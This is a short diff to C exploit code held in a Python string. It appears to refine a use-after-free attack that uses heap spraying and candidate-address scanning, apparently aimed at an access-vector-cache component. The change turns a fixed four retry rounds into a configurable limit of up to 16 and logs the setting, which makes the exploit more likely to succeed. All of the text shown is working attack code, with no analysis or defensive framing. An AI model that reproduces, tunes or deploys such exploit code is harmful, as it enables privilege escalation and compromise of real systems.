@@ -706,7 +706,11 @@ AVC_PARENT = r'''    int avc_ok = 0;
 #endif
     (void)direct_uaf_write_syn(R + 0x1c, spray_n, spread_ms);
     spray_drain();
-    for (int round = 0; round < 4 && !avc_ok; round++) {
+    int avc_max_rounds = (int)attempts;
+    if (avc_max_rounds < 1) avc_max_rounds = 4;
+    else if (avc_max_rounds > 16) avc_max_rounds = 16;
+    printf("[*] avc: max_rounds=%d (--attempts=%ld)\n", avc_max_rounds, attempts);
+    for (int round = 0; round < avc_max_rounds && !avc_ok; round++) {
         struct {
             uint64_t cand[8];
             uint32_t ncand;
